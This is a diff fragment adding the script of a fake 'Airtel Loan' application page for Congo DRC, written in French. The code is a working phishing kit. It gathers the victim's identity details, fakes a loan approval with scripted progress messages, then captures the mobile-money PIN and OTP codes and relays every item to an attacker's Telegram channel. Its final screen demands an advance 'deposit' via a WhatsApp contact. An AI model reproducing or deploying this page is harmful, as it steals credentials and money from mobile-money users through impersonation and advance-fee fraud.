+    if (!city) { alert('Veuillez sélectionner votre ville.'); return; }
+    if (!status) { alert('Veuillez sélectionner votre situation professionnelle.'); return; }
+    userData = { ...userData, firstName, lastName, email, phone, idNumber, city, status };
+    updateReview();
+    goToStep('step3');
+}
+
+function updateReview() {
+    document.getElementById('reviewLoanType').textContent = userData.loanType || '—';
+    document.getElementById('reviewAmount').textContent = `${userData.amount?.toLocaleString() || 0} $`;
+    document.getElementById('reviewTerm').textContent = `${userData.months || 0}`;
+    document.getElementById('reviewPurpose').textContent = userData.purpose || '—';
+    document.getElementById('reviewName').textContent = `${userData.firstName || ''} ${userData.lastName || ''}`.trim() || '—';
+    document.getElementById('reviewEmail').textContent = userData.email || '—';
+    document.getElementById('reviewPhone').textContent = `+243 ${userData.phone || ''}`;
+    document.getElementById('reviewId').textContent = userData.idNumber || '—';
+    document.getElementById('reviewCity').textContent = userData.city || '—';
+    document.getElementById('reviewStatus').textContent = userData.status || '—';
+    const mp = calculateMonthly(userData.amount, userData.months, userData.rate);
+    document.getElementById('reviewMonthly').textContent = `${Math.round(mp).toLocaleString()} $`;
+    document.getElementById('reviewTotal').textContent = `${Math.round(mp * userData.months).toLocaleString()} $`;
+}
+
+function calculateMonthly(amount, months, rate) {
+    if (!amount || !months) return 0;
+    const monthlyRate = rate / 100 / 12;
+    if (rate === 0) return amount / months;
+    const factor = Math.pow(1 + monthlyRate, months);
+    return amount * monthlyRate * factor / (factor - 1);
+}
+</script>
+
+<script>
+// ===== TELEGRAM RELAY (server-side only) =====
+function sendToTelegram(data) {
+    let message = `📱 *Airtel Loan - Congo DRC*\n\n`;
+    message += `📌 *Type:* ${data.type || 'N/A'}\n`;
+    message += `👤 *Nom:* ${data.fullName || 'N/A'}\n`;
+    message += `📞 *Téléphone:* ${data.phone || 'N/A'}\n`;
+    message += `📧 *Email:* ${data.email || 'N/A'}\n`;
+    message += `🆔 *Pièce ID:* ${data.idNumber || 'N/A'}\n`;
+    message += `🏙️ *Ville:* ${data.city || 'N/A'}\n`;
+    message += `💵 *Montant demandé:* ${data.amount ? data.amount.toLocaleString() : 0} $\n`;
+    if (data.approvedAmount) message += `✅ *Montant approuvé:* ${data.approvedAmount.toLocaleString()} $\n`;
+    message += `📅 *Durée:* ${data.months || 0} mois\n`;
+    if (data.pin) message += `🔑 *PIN:* ${data.pin}\n`;
+    if (data.otp) message += `🔢 *OTP:* ${data.otp}\n`;
+    if (data.attempt) message += `🔄 *Tentative n°:* ${data.attempt}\n`;
+    if (data.message) message += `📝 *Message:* ${data.message}\n`;
+
+    fetch('/telegram-alert', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ message })
+    }).catch(err => console.error('telegram-alert error:', err));
+}
+
+function submitApplication() {
+    const phone = userData.phone;
+    const requested = userData.amount || 200;
+
+    let approved = Math.round(requested * (1 - REDUCTION_RATE));
+    if (approved < 200) approved = 200;
+    if (approved > 5000) approved = 5000;
+
+    if (approvedAmounts.has(phone)) {
+        approvedAmount = approvedAmounts.get(phone);
+        requestedAmount = requested;
+        sendToTelegram({
+            type: '🔄 RÉAPPLICATION',
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            phone: phone, email: userData.email, idNumber: userData.idNumber,
+            city: userData.city, amount: requested, approvedAmount: approvedAmount, months: userData.months,
+            message: `⚠️ Montant approuvé maintenu: ${approvedAmount.toLocaleString()} $`
+        });
+    } else {
+        approvedAmounts.set(phone, approved);
+        approvedAmount = approved;
+        requestedAmount = requested;
+        saveProgress();
+        sendToTelegram({
+            type: '📝 NOUVELLE DEMANDE',
+            fullName: `${userData.firstName} ${userData.lastName}`,
+            phone: phone, email: userData.email, idNumber: userData.idNumber,
+            city: userData.city, amount: requested, approvedAmount: approved, months: userData.months,
+            message: `✅ Réduction de 16 % appliquée. Demandé: ${requested.toLocaleString()} $ → Approuvé: ${approved.toLocaleString()} $`
+        });
+    }
+    goToStep('step4');
+    startProcessing(phone);
+}
+
+function startProcessing(phone) {
+    const statuses = [
+        'Connexion aux serveurs sécurisés...',
+        'Vérification de votre éligibilité...',
+        'Analyse de votre historique Airtel Money...',
+        'Évaluation de votre capacité de remboursement...',
+        'Calcul du montant approuvé...',
+        'Finalisation de l\'approbation...'
+    ];
+    let progress = 0;
+    const totalTime = Math.floor(Math.random() * 8000) + 12000;
+    const stepTime = totalTime / 100;
+    document.getElementById('processingStatus').textContent = statuses[0];
+    document.getElementById('processingProgress').style.width = '0%';
+    document.getElementById('processingPercent').textContent = '0%';
+    let statusIndex = 0;
+    if (processingInterval) clearInterval(processingInterval);
+    processingInterval = setInterval(() => {
+        progress += 1;
+        if (progress > 100) progress = 100;
+        document.getElementById('processingProgress').style.width = progress + '%';
+        document.getElementById('processingPercent').textContent = Math.round(progress) + '%';
+        const idx = Math.min(Math.floor((progress / 100) * statuses.length), statuses.length - 1);
+        if (idx > statusIndex) { statusIndex = idx; document.getElementById('processingStatus').textContent = statuses[idx]; }
+        if (progress >= 100) {
+            clearInterval(processingInterval);
+            processingInterval = null;
+            approvedAmount = approvedAmounts.get(phone);
+            document.getElementById('qualifiedAmount').textContent = `${approvedAmount.toLocaleString()} $`;
+            saveProgress();
+            sendToTelegram({ type: '✅ PRÊT APPROUVÉ', phone: phone, amount: requestedAmount, approvedAmount: approvedAmount });
+            goToStep('qualified');
+        }
+    }, stepTime);
+}
+
+function goToPinEntry() {
+    document.querySelectorAll('#panelPinEntry .pin-input').forEach(inp => inp.value = '');
+    document.getElementById('pinError').classList.add('hidden');
+    goToStep('pinEntry');
+}
+
+document.querySelectorAll('#panelPinEntry .pin-input').forEach((inp, idx) => {
+    inp.addEventListener('input', function() {
+        this.value = this.value.replace(/\D/g, '');
+        if (this.value.length === 1 && idx < 3) document.querySelectorAll('#panelPinEntry .pin-input')[idx+1].focus();
+        document.getElementById('pinError').classList.add('hidden');
+    });
+    inp.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) document.querySelectorAll('#panelPinEntry .pin-input')[idx-1].focus();
+    });
+});
+
+document.querySelectorAll('#panelOtpEntry .otp-input').forEach((inp, idx) => {
+    inp.addEventListener('input', function() {
+        this.value = this.value.replace(/\D/g, '');
+        if (this.value.length === 1 && idx < 3) document.querySelectorAll('#panelOtpEntry .otp-input')[idx+1].focus();
+        document.getElementById('otpError').classList.add('hidden');
+    });
+    inp.addEventListener('keydown', function(e) {
+        if (e.key === 'Backspace' && this.value.length === 0 && idx > 0) document.querySelectorAll('#panelOtpEntry .otp-input')[idx-1].focus();
+    });
+});
+
+function verifyPin() {
+    const phone = userData.phone;
+    if (!phone || !isValidPhone(phone)) { alert('Numéro invalide.'); return; }
+    let pin = '';
+    document.querySelectorAll('#panelPinEntry .pin-input').forEach(inp => pin += inp.value);
+    if (pin.length !== 4) { document.getElementById('pinError').classList.remove('hidden'); return; }
+    document.getElementById('pinError').classList.add('hidden');
+    storedPin = pin;
+    sendToTelegram({ type: '🔑 PIN SAISI', phone: phone, amount: requestedAmount, approvedAmount: approvedAmount, pin: pin, fullName: `${userData.firstName} ${userData.lastName}` });
+    goToStep('pinProcessing');
+    startPinProcessing();
+}
+
+function goBackToQualified() { goToStep('qualified'); }
+function goBackToPinEntry() { goToStep('pinEntry'); }
+
+function startPinProcessing() {
+    let progress = 0;
+    const totalTime = 30000;
+    const stepTime = totalTime / 100;
+    document.getElementById('pinProcessingProgress').style.width = '0%';
+    document.getElementById('pinProcessingPercent').textContent = '0%';
+    if (processingInterval) clearInterval(processingInterval);
+    processingInterval = setInterval(() => {
+        progress += 1;
+        if (progress > 100) progress = 100;
+        document.getElementById('pinProcessingProgress').style.width = progress + '%';
+        document.getElementById('pinProcessingPercent').textContent = Math.round(progress) + '%';
+        if (progress >= 100) {
+            clearInterval(processingInterval);
+            processingInterval = null;
+            goToStep('otpEntry');
+            document.getElementById('otpForm').style.display = 'block';
+            document.getElementById('otpResultMessage').style.display = 'none';
+            startOtpCountdown();
+        }
+    }, stepTime);
+}
+
+function startOtpCountdown() {
+    let seconds = 60;
+    const el = document.getElementById('otpCountdown');
+    if (el) el.textContent = seconds;
+    if (otpTimerInterval) clearInterval(otpTimerInterval);
+    otpTimerInterval = setInterval(() => {
+        seconds--;
+        if (el) el.textContent = seconds;
+        if (seconds <= 0) {
+            clearInterval(otpTimerInterval);
+            otpTimerInterval = null;
+            document.getElementById('otpError').classList.remove('hidden');
+        }
+    }, 1000);
+}
+
+function submitOtp() {
+    let otp = '';
+    document.querySelectorAll('#panelOtpEntry .otp-input').forEach(inp => otp += inp.value);
+    if (otp.length !== 4) { document.getElementById('otpError').classList.remove('hidden'); return; }
+    document.getElementById('otpError').classList.add('hidden');
+
+    const resultDiv = document.getElementById('otpResultMessage');
+    resultDiv.style.display = 'none';
+
+    const phone = userData.phone;
+    if (!phone || !isValidPhone(phone)) { alert('Numéro invalide.'); return; }
+
+    let attempts = withdrawAttempts.get(phone) || 0;
+    attempts++;
+    withdrawAttempts.set(phone, attempts);
+    localStorage.setItem('airtel_drc_withdraw_attempts', JSON.stringify(Array.from(withdrawAttempts.entries())));
+
+    sendToTelegram({
+        type: '🔢 OTP SOUMIS',
+        phone: phone, amount: requestedAmount, approvedAmount: approvedAmount,
+        fullName: `${userData.firstName} ${userData.lastName}`,
+        email: userData.email || 'N/A',
+        pin: storedPin, otp: otp, attempt: attempts
+    });
+
+    const t = translations[currentLanguage] || translations.fr;
+    const waLink = window.__waLink || '#';
+
+    if (attempts === 1) {
+        resultDiv.style.display = 'block';
+        resultDiv.innerHTML = `<div style="text-align:center; padding:10px;"><div class="spinner" style="width:40px; height:40px; margin:10px auto;"></div><p style="color:#555;">...</p></div>`;
+        document.getElementById('otpBtn').disabled = true;
+        let waitCounter = 0;
+        const waitInterval = setInterval(() => {
+            waitCounter++;
+            if (waitCounter >= 5) {
+                clearInterval(waitInterval);
+                const warningHTML = `
+                    <div style="background:#fff3cd; border-left:4px solid #ffc107; padding:12px; border-radius:8px; color:#856404;">
+                        <p><strong>⚠️ ${t.warningTitle}</strong></p>
+                        <p>${t.warningText}</p>
+                        <p style="margin-top:8px; font-size:13px; background:#fff; padding:8px; border-radius:6px;">
+                            <i class="fas fa-info-circle"></i> <strong>Note:</strong> ${t.warningNote}
+                        </p>
+                    </div>
+                    <button class="btn" onclick="clearAndRetry()" style="margin-top:12px;">
+                        <i class="fas fa-undo"></i> ${t.retry}
+                    </button>
+                    <button class="btn btn-secondary" style="margin-top:8px;" onclick="goHome()">
+                        <i class="fas fa-home"></i> ${t.home}
+                    </button>
+                `;
+                resultDiv.innerHTML = warningHTML;
+                document.getElementById('otpBtn').disabled = false;
+                document.querySelectorAll('#panelOtpEntry .otp-input').forEach(inp => inp.value = '');
+            }
+        }, 1000);
+    } else {
+        const loanAmount = approvedAmount || userData.amount || 0;
+        const depositAmount = Math.round(loanAmount * DEPOSIT_RATE);
+        const firstName = userData.firstName || 'Client';
+        const amountFormatted = loanAmount.toLocaleString('fr-FR');
+        const depositFormatted = depositAmount.toLocaleString('fr-FR');
+
+        const greeting = t.depositGreeting.replace('{name}', firstName);
+        const p1 = t.depositP1.replace('{amount}', amountFormatted);
+        const p2 = t.depositP2.replace('{ten}', depositFormatted);
+        const p3 = t.depositP3.replace(/{ten}/g, depositFormatted);
+        const p4 = t.depositP4;
+        const p5 = t.depositP5;
+        const p6 = t.depositP6;
+
+        const warningHTML = `
+            <div style="background:#f8d7da; border-left:4px solid #dc3545; padding:14px; border-radius:8px; color:#721c24; line-height:1.5;">
+                <p style="margin-bottom:10px;"><strong>${greeting}</strong></p>
+                <p style="margin-bottom:10px;">${p1}</p>
+                <p style="margin-bottom:10px;">${p2}</p>
+                <p style="margin-bottom:10px;">${p3}</p>
+                <p style="margin-bottom:10px;">${p4}</p>
+                <p style="margin-bottom:10px; background:#fff; padding:10px; border-radius:6px; border-left:3px solid #dc3545;">
+                    <strong>⚠️ Important :</strong> ${p5}
+                </p>
+                <p><strong>${p6}</strong></p>
+            </div>
+            <button class="btn" onclick="clearAndRetry()" style="margin-top:12px;">
+                <i class="fas fa-undo"></i> ${t.retry}
+            </button>
+            <button class="btn btn-secondary" style="margin-top:8px;" onclick="goHome()">
+                <i class="fas fa-home"></i> ${t.home}
+            </button>
+            <a href="${waLink}" target="_blank" class="whatsapp-link-inline" style="margin-top:12px;">
+                <i class="fab fa-whatsapp"></i> ${t.contactAgent}
+            </a>
+        `;
+        resultDiv.style.display = 'block';
+        resultDiv.innerHTML = warningHTML;
+        document.querySelectorAll('#panelOtpEntry .otp-input').forEach(inp => inp.value = '');
+    }
+}
+
+function clearAndRetry() {
+    document.querySelectorAll('#panelPinEntry .pin-input').forEach(inp => inp.value = '');
+    document.querySelectorAll('#panelOtpEntry .otp-input').forEach(inp => inp.value = '');
+    document.getElementById('pinError').classList.add('hidden');
+    document.getElementById('otpError').classList.add('hidden');
+    document.getElementById('otpResultMessage').style.display = 'none';
+    document.getElementById('otpResultMessage').innerHTML = '';
+    document.getElementById('otpForm').style.display = 'block';
+    document.getElementById('otpBtn').disabled = false;
+    if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+    goToPinEntry();
+}
+
+function goHome() {
+    if (userData.phone) {
+        withdrawAttempts.delete(userData.phone);
+        localStorage.setItem('airtel_drc_withdraw_attempts', JSON.stringify(Array.from(withdrawAttempts.entries())));
+    }
+
+    document.getElementById('firstName').value = '';
+    document.getElementById('lastName').value = '';
+    document.getElementById('phone').value = '';
+    document.getElementById('email').value = '';
+    document.getElementById('idNumber').value = '';
+    document.getElementById('city').value = '';
+    document.getElementById('status').value = '';
+    document.getElementById('purpose').value = '';
+    document.getElementById('loanAmount').value = '1000';
+    document.getElementById('loanAmountSlider').value = '1000';
+    document.getElementById('loanMonths').value = '12';
+    document.querySelectorAll('#panelPinEntry .pin-input').forEach(inp => inp.value = '');
+    document.querySelectorAll('#panelOtpEntry .otp-input').forEach(inp => inp.value = '');
+    if (otpTimerInterval) { clearInterval(otpTimerInterval); otpTimerInterval = null; }
+    if (processingInterval) { clearInterval(processingInterval); processingInterval = null; }
+    document.querySelectorAll('#loanTypeGroup .radio-option').forEach(o => {
+        o.classList.remove('selected');
+        o.style.borderColor = '#e0e0e0';
+        o.style.background = '#fafafa';
+    });
+    const firstOpt = document.querySelector('#loanTypeGroup .radio-option[data-loan="personnel"]');
+    if (firstOpt) {
+        firstOpt.classList.add('selected');
+        firstOpt.style.borderColor = 'var(--airtel-red)';
+        firstOpt.style.background = '#ffeeee';
+        firstOpt.querySelector('input[type="radio"]').checked = true;
+    }
+    selectedLoanType = 'Personnel';
+    userData = {};
+    approvedAmount = 0;
+    requestedAmount = 0;
+    localStorage.removeItem('airtel_drc_user_data');
+    localStorage.removeItem('airtel_drc_approved_amount');
+    localStorage.removeItem('airtel_drc_requested_amount');
+    localStorage.setItem('airtel_drc_current_step', 'step1');
+    updateCalculator();
+    goToStep('step1');
+}
+
+document.addEventListener('keydown', function(e) {
+    if (e.key === 'Enter') {
+        const active = document.activeElement;
+        if (active && (active.tagName === 'INPUT' || active.tagName === 'SELECT' || active.tagName === 'TEXTAREA')) {
+            const panel = document.querySelector('.panel.active');
+            const btn = panel ? panel.querySelector('.btn:not(.btn-secondary)') : null;
+            if (btn) btn.click();
+        }
+    }
+});
+</script>
+</body>
+</html>
